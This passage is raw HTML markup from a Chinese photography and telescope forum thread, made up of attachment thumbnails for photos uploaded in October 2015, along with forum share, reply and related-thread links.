+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763589" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763589&amp;handlekey=savephoto_763589">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763587" class="guestviewthumb_cur" aid="763587" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/87_100_100.jpg" makefile="forum.php?mod=image&aid=763587&size=100x100&key=dd14ab947de879b3&type=1" inpost="1" alt="_DSC2064.JPG" title="_DSC2064.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763587_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2064.JPG</strong> <em class="xg1">(162 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTg3fGMzZTdjODg2fDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763587" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763587&amp;handlekey=savephoto_763587">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763586" class="guestviewthumb_cur" aid="763586" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/86_100_100.jpg" makefile="forum.php?mod=image&aid=763586&size=100x100&key=93dc6313066ef954&type=1" inpost="1" alt="_DSC2058.JPG" title="_DSC2058.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763586_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2058.JPG</strong> <em class="xg1">(170.92 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTg2fGQ3ZTBiYzBjfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763586" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763586&amp;handlekey=savephoto_763586">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763585" class="guestviewthumb_cur" aid="763585" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/85_100_100.jpg" makefile="forum.php?mod=image&aid=763585&size=100x100&key=b2397e1b39a6d7a9&type=1" inpost="1" alt="_DSC2055.JPG" title="_DSC2055.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763585_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2055.JPG</strong> <em class="xg1">(157.09 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTg1fGJjNGY1ODIzfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763585" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763585&amp;handlekey=savephoto_763585">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763584" class="guestviewthumb_cur" aid="763584" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/84_100_100.jpg" makefile="forum.php?mod=image&aid=763584&size=100x100&key=d954d8d6638d5d1f&type=1" inpost="1" alt="_DSC2052.JPG" title="_DSC2052.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763584_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2052.JPG</strong> <em class="xg1">(109.29 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTg0fGU1MDhjMTg0fDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763584" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763584&amp;handlekey=savephoto_763584">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763583" class="guestviewthumb_cur" aid="763583" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/83_100_100.jpg" makefile="forum.php?mod=image&aid=763583&size=100x100&key=7ff779ecd1ab29e3&type=1" inpost="1" alt="_DSC2049.JPG" title="_DSC2049.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763583_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2049.JPG</strong> <em class="xg1">(122.36 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTgzfGNhYjFmOGYxfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763583" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763583&amp;handlekey=savephoto_763583">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763582" class="guestviewthumb_cur" aid="763582" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/82_100_100.jpg" makefile="forum.php?mod=image&aid=763582&size=100x100&key=fd9ffa522a0a3c13&type=1" inpost="1" alt="_DSC2045.JPG" title="_DSC2045.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763582_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2045.JPG</strong> <em class="xg1">(158.75 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTgyfDExNjMzNjU4fDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763582" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763582&amp;handlekey=savephoto_763582">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763581" class="guestviewthumb_cur" aid="763581" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/81_100_100.jpg" makefile="forum.php?mod=image&aid=763581&size=100x100&key=c0e7a3384ffcd29f&type=1" inpost="1" alt="_DSC2043.JPG" title="_DSC2043.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763581_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2043.JPG</strong> <em class="xg1">(157.7 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTgxfDc4NWIzYTExfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763581" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763581&amp;handlekey=savephoto_763581">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763580" class="guestviewthumb_cur" aid="763580" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/80_100_100.jpg" makefile="forum.php?mod=image&aid=763580&size=100x100&key=ee3855eae91a414e&type=1" inpost="1" alt="_DSC2039.JPG" title="_DSC2039.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763580_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2039.JPG</strong> <em class="xg1">(141.96 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTgwfDZhOGUyZmU4fDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763580" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763580&amp;handlekey=savephoto_763580">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763579" class="guestviewthumb_cur" aid="763579" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/79_100_100.jpg" makefile="forum.php?mod=image&aid=763579&size=100x100&key=de9e78ea7bae2001&type=1" inpost="1" alt="_DSC2037.JPG" title="_DSC2037.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763579_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2037.JPG</strong> <em class="xg1">(177.58 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTc5fDk3YmM3NjgzfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763579" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763579&amp;handlekey=savephoto_763579">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763578" class="guestviewthumb_cur" aid="763578" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/78_100_100.jpg" makefile="forum.php?mod=image&aid=763578&size=100x100&key=42a93d96bab6b12a&type=1" inpost="1" alt="_DSC2029.JPG" title="_DSC2029.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763578_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2029.JPG</strong> <em class="xg1">(190.82 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTc4fDY5N2QzNmNkfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763578" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763578&amp;handlekey=savephoto_763578">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763577" class="guestviewthumb_cur" aid="763577" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/77_100_100.jpg" makefile="forum.php?mod=image&aid=763577&size=100x100&key=bc7840de747a87f5&type=1" inpost="1" alt="_DSC2023.JPG" title="_DSC2023.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763577_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2023.JPG</strong> <em class="xg1">(186.67 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTc3fDk2NzUwZWUwfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763577" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763577&amp;handlekey=savephoto_763577">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763576" class="guestviewthumb_cur" aid="763576" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/76_100_100.jpg" makefile="forum.php?mod=image&aid=763576&size=100x100&key=88a6280789c2557f&type=1" inpost="1" alt="_DSC2019.JPG" title="_DSC2019.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763576_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2019.JPG</strong> <em class="xg1">(319.65 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTc2fDIxNzlmZTMxfDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763576" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763576&amp;handlekey=savephoto_763576">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+
+<ignore_js_op>
+<style>.guestviewthumb {margin:10px auto; text-align:center;}.guestviewthumb a {font-size:12px;}.guestviewthumb_cur {cursor:url("static/image/common/scf.gif"), default; max-width:100px;}.ie6 .guestviewthumb_cur { width:100px !important;}</style>
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_763575" class="guestviewthumb_cur" aid="763575" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/75_100_100.jpg" makefile="forum.php?mod=image&aid=763575&size=100x100&key=f699d17a46ac7d65&type=1" inpost="1" alt="_DSC2016.JPG" title="_DSC2016.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_763575_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>_DSC2016.JPG</strong> <em class="xg1">(331.24 KB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NzYzNTc1fDYyM2ZlMDFifDE3OTcwODg5NDR8MHwzNjgxODQ%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_763575" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=763575&amp;handlekey=savephoto_763575">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2015-10-23 15:25 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+</div><br />
+</td></tr></table>
+<div class="ptg mbm mtn">
+<a title="望远镜" href="misc.php?mod=tag&amp;id=24300" target="_blank">望远镜</a></div>
+<div class="pattl">
+
+
+<ignore_js_op>
+
+<dl class="tattl attm">
+<dt></dt>
+<dd>
+
+
+
+<div class="guestviewthumb">
+<img id="aimg_763588" class="guestviewthumb_cur" aid="763588" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/76/35/88_100_100.jpg" makefile="forum.php?mod=image&aid=763588&size=100x100&key=eaed44033a56d6d0&type=1" alt="_DSC2065.JPG" title="_DSC2065.JPG"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+
+</dd>
+</dl>
+
+</ignore_js_op>
+
+</div>
+
+</div>
+<div id="comment_3929844" class="cm">
+</div>
+
+<div id="post_rate_div_3929844"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div id="p_btn" class="mtw mbm hm cl">
+<div class="tshare cl">
+<b>分享到:&nbsp;</b>
+
+<a href="https://bbs.imufu.cn/home.php?mod=spacecp&ac=plugin&id=qqconnect:spacecp&pluginop=share&sh_type=4&thread_id=368184" id="k_share_to_qq" title="QQ好友和群" target="_blank"><i><img src="static/image/common/qq_share.png" alt="QQ好友和群" />QQ好友和群</i></a>
+<a href="#" id="k_qqshare" onclick="postToQzone();return false;" title="QQ空间"><i><img src="static/image/common/qzone.gif" alt="QQ空间" />QQ空间</i></a>
+</div>
+<a href="https://bbs.imufu.cn/home.php?mod=spacecp&amp;ac=favorite&amp;type=thread&amp;id=368184&amp;formhash=a9623b0e" id="k_favorite" onclick="showWindow(this.id, this.href, 'get', 0);" onmouseover="this.title = $('favoritenumber').innerHTML + ' 人收藏'" title="收藏本帖"><i><em class="fico-star fc-l" title="收藏"></em>收藏<span id="favoritenumber" style="display:none">0</span></i></a>
+<a class="followp" href="home.php?mod=spacecp&amp;ac=follow&amp;op=relay&amp;tid=368184&amp;from=forum" onclick="showWindow('relaythread', this.href, 'get', 0);" title="转播求扩散"><i><em class="fico-launch fc-p" title="转播"></em>转播</i></a>
+<a class="sharep" href="home.php?mod=spacecp&amp;ac=share&amp;type=thread&amp;id=368184" onclick="showWindow('sharethread', this.href, 'get', 0);" title="分享推精华"><i><em class="fico-share fc-p" title="分享"></em>分享</i></a>
+<a href="https://bbs.imufu.cn/forum.php?mod=collection&amp;action=edit&amp;op=addthread&amp;tid=368184" id="k_collect" onclick="showWindow(this.id, this.href);return false;" onmouseover="this.title = $('collectionnumber').innerHTML + ' 人淘帖'" title="淘好帖进专辑"><i><em class="fico-collection fc-p" alt="淘帖"></em>淘帖<span id="collectionnumber" style="display:none">0</span></i></a>
+<a id="recommend_add" href="forum.php?mod=misc&amp;action=recommend&amp;do=add&amp;tid=368184&amp;hash=a9623b0e"  onclick="showWindow('login', this.href)" onmouseover="this.title = $('recommendv_add').innerHTML + ' 人顶~'" title="顶一下"><i><em class="fico-thumbup fc-l" title="顶~"></em>顶~<span id="recommendv_add" style="display:none">0</span></i></a>
+<a id="recommend_subtract" href="forum.php?mod=misc&amp;action=recommend&amp;do=subtract&amp;tid=368184&amp;hash=a9623b0e"  onclick="showWindow('login', this.href)" onmouseover="this.title = $('recommendv_subtract').innerHTML + ' 人砸~'" title="踩一下"><i><em class="fico-thumbdown fc-n" title="砸~"></em>砸~<span id="recommendv_subtract" style="display:none">0</span></i></a>
+</div>
+<div class="mtw mbw">
+<h3 class="pbm mbm bbda">相关帖子</h3>
+<ul class="xl xl2 cl"><li>&#8226; <a href="https://bbs.imufu.cn/thread-799245-1-1.html" title="博冠BOSMA望远镜摄影照片集锦" target="_blank">博冠BOSMA望远镜摄影照片集锦</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-796793-1-1.html" title="副镜遮挡、MTF、扩展衍射像分析、PSF" target="_blank">副镜遮挡、MTF、扩展衍射像分析、PSF</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-774809-1-1.html" title="蔡司 Carl Zeiss 外科显微镜镜身" target="_blank">蔡司 Carl Zeiss 外科显微镜镜身</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-765884-1-1.html" title="翻译：初学者器材选择和观测指南" target="_blank">翻译：初学者器材选择和观测指南</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-415471-1-1.html" title="【重磅新品发布】旗云MS ED 16X70 双筒望远镜 全新发布" target="_blank">【重磅新品发布】旗云MS ED 16X70 双筒望远镜 全新发布</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-415308-1-1.html" title="这里有天文爱好者喜欢的天文科普望远镜" target="_blank">这里有天文爱好者喜欢的天文科普望远镜</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-415305-1-1.html" title="出一批专业级显微镜 或者换望远镜" target="_blank">出一批专业级显微镜 或者换望远镜</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-415300-1-1.html" title="Sky-Watcher星达BKP150750天文望远镜 EQ3信达小黑高清专业入门" target="_blank">Sky-Watcher星达BKP150750天文望远镜 EQ3信达小黑高清专业入门</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-415286-1-1.html" title="154MM F8 1200 DKD多层镀膜 今天到货" target="_blank">154MM F8 1200 DKD多层镀膜 今天到货</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-415285-1-1.html" title="154MM F8 1200 DKD多层镀膜 今天到货" target="_blank">154MM F8 1200 DKD多层镀膜 今天到货</a></li>
+</ul>
+</div>
+<div class="sign"><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-0430746722172698"
+     crossorigin="anonymous"></script>
+<ins class="adsbygoogle"
+     style="display:block; text-align:center;"
+     data-ad-layout="in-article"
+     data-ad-format="fluid"
+     data-ad-client="ca-pub-0430746722172698"
+     data-ad-slot="9431240026"></ins>
+<script>
+     (adsbygoogle = window.adsbygoogle || []).push({});
+</script></div>
+</td>
+</tr>
+<tr id="_postposition3929844"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=9&amp;tid=368184&amp;reppost=3929844&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3929844" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3929844', 'misc.php?mod=report&rtype=post&rid=3929844&tid=368184&fid=9', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3929844_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=stick&amp;idtype=tid&amp;id=368184" id="a_stick" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/stick.small.gif" />置顶卡</a></li>
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=highlight&amp;idtype=tid&amp;id=368184" id="a_stick" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/highlight.small.gif" />变色卡</a></li>
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=jack&amp;idtype=tid&amp;id=368184" id="a_jack" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/jack.small.gif" />千斤顶</a></li>
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3929844:368184" id="a_namepost_3929844" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3929844')</script>
+</div>
+</div>
+</td>
